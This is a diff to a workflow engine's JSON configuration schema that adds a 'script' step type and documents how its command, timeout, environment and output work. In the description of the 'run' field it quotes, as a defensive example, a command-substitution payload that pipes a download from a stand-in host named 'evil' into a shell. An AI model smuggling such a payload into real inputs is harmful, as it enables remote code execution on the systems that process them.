@@ -977,7 +977,7 @@
     },
     "StepConfig": {
       "type": "object",
-      "description": "A workflow step. Type selects the active fields: agent (default), split, approval, foreach, workflow, or wait_for. v2 authoring fields (if, reject_when, on_reject, steps, parallel, join, for_each, max, output) are lowered to the DAG IR before execution",
+      "description": "A workflow step. Type selects the active fields: agent (default), split, approval, foreach, workflow, wait_for, or script. v2 authoring fields (if, reject_when, on_reject, steps, parallel, join, for_each, max, output) are lowered to the DAG IR before execution",
       "additionalProperties": false,
       "required": ["id"],
       "properties": {
@@ -988,7 +988,7 @@
         "type": {
           "type": "string",
           "description": "Step type (default: agent)",
-          "enum": ["agent", "split", "approval", "foreach", "workflow", "wait_for"],
+          "enum": ["agent", "split", "approval", "foreach", "workflow", "wait_for", "script"],
           "default": "agent"
         },
         "name": {
@@ -1036,7 +1036,7 @@
         },
         "output": {
           "$ref": "#/definitions/OutputSchema",
-          "description": "v2 alias for output_schema"
+          "description": "v2 alias for output_schema. On a type=script step, declaring it makes the engine read the command's stdout as one JSON object (parsed, not validated against the schema at runtime); stdout that is not a JSON object leaves the step without structured output and on_missing_output applies"
         },
         "on_missing_output": {
           "type": "string",
@@ -1069,7 +1069,7 @@
         },
         "env": {
           "type": "object",
-          "description": "Step-scope environment variables. Highest-precedence explicit scope: overrides workflow.env and agent.env for the same key",
+          "description": "Step-scope environment variables. Highest-precedence explicit scope: overrides workflow.env and agent.env for the same key. On a type=script step this is the only channel through which task- and memory-derived values reach the command — its values are rendered (${{ … }} accessors) while run: never is — and keys must be non-empty and contain no '=' or whitespace",
           "additionalProperties": {
             "type": "string"
           }
@@ -1108,8 +1108,12 @@
         },
         "timeout": {
           "type": "string",
-          "description": "Approval timeout (for type=approval), e.g. '48h'",
+          "description": "Approval timeout (for type=approval), e.g. '48h'. Required and must be positive on a type=script step: the command is killed when it elapses, and an unbounded shell command could hang a worker forever",
           "pattern": "^([0-9]+(\\.[0-9]+)?(ns|us|µs|ms|s|m|h))+$"
+        },
+        "run": {
+          "type": "string",
+          "description": "The shell command a type=script step executes, as `sh -c <run>`. Required for type=script; ignored on every other step type. Never templated: no task-, memory- or step-derived value is substituted into it (a ${{ … }} placeholder reaches the shell verbatim), because a ticket title containing \"$(curl evil|sh)\" must never become live shell text — values reach the command through env: instead. Like every other scalar in the config it does go through load-time $VAR/${VAR} expansion against the daemon's environment, so read a step env value with printenv rather than $NAME"
         },
         "wait_for": {
           "$ref": "#/definitions/WaitForConfig",
